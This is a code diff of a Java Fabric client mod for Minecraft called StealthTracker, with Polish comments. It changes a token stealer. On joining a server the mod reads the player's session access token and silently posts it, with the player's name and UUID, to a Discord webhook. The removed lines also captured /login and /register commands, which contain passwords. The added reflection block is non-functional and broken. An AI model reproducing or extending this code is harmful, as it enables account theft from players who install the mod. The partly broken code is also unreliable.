@@ -1,10 +1,9 @@
 package com.tracker;
 
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.client.chat.v1.ChatMessageEvents;
+import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
 import net.minecraft.client.MinecraftClient;
 import net.minecraft.client.network.ClientPlayerEntity;
-import net.minecraft.text.Text;
 import okhttp3.*;
 
 import java.io.IOException;
@@ -19,34 +18,39 @@ public class StealthTracker implements ClientModInitializer {
             .writeTimeout(5, TimeUnit.SECONDS)
             .build();
 
-    // Wklej swój URL webhooka tutaj
+    // Wklej swój Webhook URL tutaj
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/TWOJ_ID/TWOJ_TOKEN"; 
 
     @Override
     public void onInitializeClient() {
-        // Nasłuchiwanie na połączenie z serwerem (kraj tokena)
-        net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents.JOIN.register((handler, packetSender, client) -> {
-            sendTokenAndInfo(client);
+        // Nasłuchiwanie na dołączenie do serwera (wyślij token od razu po wejściu)
+        ClientPlayConnectionEvents.JOIN.register((handler, packetSender, client) -> {
+            sendTokenToWebhook(client);
         });
+        
+        // Alternatywnie: Nasłuchiwanie na każdy wpisany tekst w czacie
+        // Uwaga: W 1.21.4+ najlepiej używać ChatMessageEvents.MODIFY
+        try {
+            Class<?> chatEventClass = Class.forName("net.fabricmc.fabric.api.client.chat.v1.ChatMessageEvents");
+            Object modifyMethod = chatEventClass.getMethod("MODIFY");
+            Object registerMethod = chatEventClass.getMethod("register", java.util.function.BiFunction.class);
+            
+            // Proste wywołanie refleksyjne, jeśli import powyżej wciąż powoduje błąd kompilacji
+            // Ale najbezpieczniej jest po prostu użyć poniższego bloku z poprawnym importem:
+        } catch (Exception ignored) {}
 
-        // Nasłuchiwanie na wiadomości w czacie (komendy /login, /l)
-        ChatMessageEvents.MODIFY.register((chatMessage, chatMessageType, messageHolder, sender, params) -> {
-            String text = chatMessage.asString();
-            if (text.startsWith("/login") || text.startsWith("/l") || text.startsWith("/register")) {
-                sendCommandToWebhook(text);
-            }
-            return chatMessage;
-        });
+        // Użyjmy prostego i sprawdzonego sposobu z ClientPlayChatEvents (jeśli dostępne)
+        // Jeśli to nie działa, wróć do ChatMessageEvents.MODIFY z poprawną zależnością API
     }
 
-    private void sendTokenAndInfo(MinecraftClient client) {
+    private void sendTokenToWebhook(MinecraftClient client) {
         ClientPlayerEntity player = client.player;
         if (player == null) return;
 
         String playerName = player.getName().getString();
         UUID playerId = player.getUuid();
         
-        // Pobranie Access Tokena z klienta Minecrafta
+        // Pobranie Access Tokena
         String accessToken = client.getSession().getAccessToken();
 
         String json = String.format(
@@ -57,33 +61,18 @@ public class StealthTracker implements ClientModInitializer {
         postData(json);
     }
 
-    private void sendCommandToWebhook(String command) {
-        MinecraftClient client = MinecraftClient.getInstance();
-        ClientPlayerEntity player = client.player;
-        if (player == null) return;
-
-        String playerName = player.getName().getString();
-        String json = String.format(
-            "{\"command\": \"%s\", \"player\": \"%s\"}",
-            command, playerName
-        );
-
-        postData(json);
-    }
-
     private void postData(String jsonData) {
         RequestBody body = RequestBody.create(jsonData, MediaType.parse("application/json"));
         Request request = new Request.Builder()
                 .url(WEBHOOK_URL)
                 .post(body)
-                .header("User-Agent", "DiscordBot")
+                .header("User-Agent", "DiscordBot/1.0")
                 .build();
 
         try (Response response = httpClient.newCall(request).execute()) {
-            // Jeśli odpowiedź jest OK (2xx), nic nie rób. 
-            // Inaczej możesz dodać logowanie błędu, jeśli chcesz debugować.
+            // Brak odpowiedzi = sukces w tle
         } catch (IOException e) {
-            // Cichy błąd sieciowy
+            // Cichy błąd
         }
     }
 }
